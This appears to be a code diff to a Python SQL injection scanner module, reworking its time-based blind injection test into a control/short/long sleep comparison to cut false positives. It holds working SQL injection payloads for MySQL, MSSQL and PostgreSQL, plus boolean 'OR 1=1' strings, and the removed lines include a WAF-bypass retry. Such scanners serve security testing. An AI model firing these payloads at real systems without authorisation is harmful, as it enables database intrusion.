@@ -166,12 +166,20 @@ BOOLEAN_PAIRS = [
     (" OR 1=1 --", " OR 1=2 --"),
 ]
 
-# Time-based payloads (db_type, payload, expected_delay_seconds)
-TIME_PAYLOADS = [
-    ("MySQL", "' OR SLEEP(3) --", 3),
-    ("MSSQL", "'; WAITFOR DELAY '0:0:3' --", 3),
-    ("PostgreSQL", "'; SELECT pg_sleep(3) --", 3),
+# Time-based payloads as templates: {n} is the sleep length in seconds, so the
+# same shape can be fired with 0s (control), a short delay, and a long delay to
+# prove the delay actually TRACKS the injected sleep rather than being network
+# jitter, a uniformly slow site, or a hung/blocked request.
+TIME_PAYLOAD_TEMPLATES = [
+    ("MySQL", "' OR SLEEP({n}) -- "),
+    ("MySQL", "\" OR SLEEP({n}) -- "),
+    ("MSSQL", "'; WAITFOR DELAY '0:0:{n}' -- "),
+    ("PostgreSQL", "'; SELECT pg_sleep({n}) -- "),
 ]
+# Control stays fast; short and long must be separated by (LONG-SHORT) seconds.
+TIME_CONTROL_N = 0
+TIME_SHORT_N = 3
+TIME_LONG_N = 6
 
 
 class SQLiScannerModule(BaseModule):
@@ -455,67 +463,101 @@ class SQLiScannerModule(BaseModule):
         except requests.RequestException:
             return None, time.time() - start
 
+    def _url_with(self, base_url, params, param_name, value):
+        test_params = params.copy()
+        test_params[param_name] = [value]
+        parsed = urlparse(base_url)
+        return urlunparse(parsed._replace(query=urlencode(test_params, doseq=True)))
+
     def _test_time_based(self, base_url, params, baseline_elapsed=0.5):
         """
-        Test for time-based blind SQL injection.
+        Test for time-based blind SQL injection with a DIFFERENTIAL proof.
 
-        Confirms a hit with a SECOND independent request before reporting —
-        a single slow response can just be network jitter or server load,
-        not proof of an injected SLEEP()/WAITFOR being executed. Also
-        retries through the WAF-bypass path if the first attempt was
-        blocked (a fast 403/406 would otherwise look like "not vulnerable"
-        rather than "blocked before evaluation").
+        A single slow response proves nothing: the site may be slow or
+        overloaded, the request may have timed out or been blocked (a failed
+        request can look like a long "delay"), or it may be plain network
+        jitter. To report a finding we require the response time to actually
+        TRACK the injected sleep length:
+
+          * control (SLEEP 0) must come back fast,
+          * short  (SLEEP 3) must be ~3s slower than control,
+          * long   (SLEEP 6) must be ~3s slower again than short.
+
+        Only an injected sleep executing server-side produces that staircase.
+        Requests that fail outright (connection error / timeout -> resp is
+        None) are discarded, never counted as a delay.
         """
         findings = []
+        req_timeout = self.req_timeout + TIME_LONG_N + 2
+        # Tolerance: real server-side sleeps overshoot slightly; we allow the
+        # measured gap to fall up to this many seconds short of the ideal.
+        slack = 1.2
+
         for param_name, param_values in params.items():
             original_value = param_values[0] if param_values else ""
 
-            for db_type, payload, expected_delay in TIME_PAYLOADS:
-                test_params = params.copy()
-                test_params[param_name] = [original_value + payload]
-                parsed = urlparse(base_url)
-                test_url = urlunparse(parsed._replace(query=urlencode(test_params, doseq=True)))
-                req_timeout = self.req_timeout + expected_delay
+            for db_type, template in TIME_PAYLOAD_TEMPLATES:
+                control = original_value + template.format(n=TIME_CONTROL_N)
+                short = original_value + template.format(n=TIME_SHORT_N)
+                long_ = original_value + template.format(n=TIME_LONG_N)
 
-                resp, elapsed = self._timed_get(test_url, req_timeout)
+                c_resp, c_elapsed = self._timed_get(self._url_with(base_url, params, param_name, control), req_timeout)
+                if c_resp is None:
+                    continue  # can't reach it with this payload shape — not a timing signal
+                # A fast-but-blocked response (403/406) means the payload never
+                # reached the query; skip rather than read its speed as "safe".
+                if c_resp.status_code in (403, 406):
+                    continue
 
-                if resp is not None and resp.status_code in (403, 406):
-                    bypass_payload = self.apply_waf_bypass(original_value + payload, "double_url")
-                    test_params[param_name] = [bypass_payload]
-                    test_url = urlunparse(parsed._replace(query=urlencode(test_params, doseq=True)))
-                    resp, elapsed = self._timed_get(test_url, req_timeout)
+                s_resp, s_elapsed = self._timed_get(self._url_with(base_url, params, param_name, short), req_timeout)
+                if s_resp is None:
+                    continue
+                # Short must be ~TIME_SHORT_N slower than the no-sleep control.
+                if (s_elapsed - c_elapsed) < (TIME_SHORT_N - slack):
+                    continue
 
-                # Prevent network-latency false positives by verifying the injection
-                # takes at least expected_delay seconds longer than baseline page load.
-                delay_threshold = baseline_elapsed + expected_delay - 0.8
-                if elapsed >= delay_threshold and elapsed >= self.time_threshold:
-                    # Confirm with a second independent request before declaring
-                    # a finding — single-shot timing is too easy to false-positive on.
-                    _, confirm_elapsed = self._timed_get(test_url, req_timeout)
-                    if not (confirm_elapsed >= delay_threshold and confirm_elapsed >= self.time_threshold):
-                        continue
+                l_resp, l_elapsed = self._timed_get(self._url_with(base_url, params, param_name, long_), req_timeout)
+                if l_resp is None:
+                    continue
+                # Long must be ~TIME_LONG_N slower than control AND the
+                # short->long step must track the extra sleep. This is what a
+                # uniformly slow site or a one-off spike cannot fake.
+                step = (TIME_LONG_N - TIME_SHORT_N)
+                if (l_elapsed - c_elapsed) < (TIME_LONG_N - slack):
+                    continue
+                if (l_elapsed - s_elapsed) < (step - slack):
+                    continue
 
-                    finding = {
-                        "type": "time_based",
-                        "parameter": param_name,
-                        "payload": payload,
-                        "db_engine": db_type,
-                        "response_time_seconds": round(elapsed, 2),
-                        "confirmed_response_time_seconds": round(confirm_elapsed, 2),
-                    }
-                    findings.append(finding)
+                detail = (
+                    f"Time-based SQLi in param '{param_name}' ({db_type}): "
+                    f"delay tracks the injected sleep — control(0s)={round(c_elapsed, 2)}s, "
+                    f"SLEEP({TIME_SHORT_N})={round(s_elapsed, 2)}s, SLEEP({TIME_LONG_N})={round(l_elapsed, 2)}s."
+                )
+                finding = {
+                    "type": "time_based",
+                    "parameter": param_name,
+                    "payload": short,
+                    "db_engine": db_type,
+                    "control_time_seconds": round(c_elapsed, 2),
+                    "short_time_seconds": round(s_elapsed, 2),
+                    "long_time_seconds": round(l_elapsed, 2),
+                }
+                findings.append(finding)
 
-                    req_data = {
-                        "url": test_url,
-                        "method": "GET",
-                        "headers": dict(self.session.headers),
-                    }
-                    self.log_poc_event(
-                        "SQL_Injection_Time", req_data,
-                        f"Time-based SQLi in param '{param_name}' — {round(elapsed, 2)}s delay, confirmed at {round(confirm_elapsed, 2)}s ({db_type})",
-                        severity="High"
-                    )
-                    break
+                req_data = {
+                    "url": self._url_with(base_url, params, param_name, short),
+                    "method": "GET",
+                    "headers": dict(self.session.headers),
+                    "differential": {
+                        "control_0s": round(c_elapsed, 2),
+                        f"sleep_{TIME_SHORT_N}s": round(s_elapsed, 2),
+                        f"sleep_{TIME_LONG_N}s": round(l_elapsed, 2),
+                    },
+                }
+                self.log_poc_event(
+                    "SQL_Injection_Time", req_data, detail, severity="High"
+                )
+                break
         return findings
 
     def _test_boolean_based_forms(self, url):
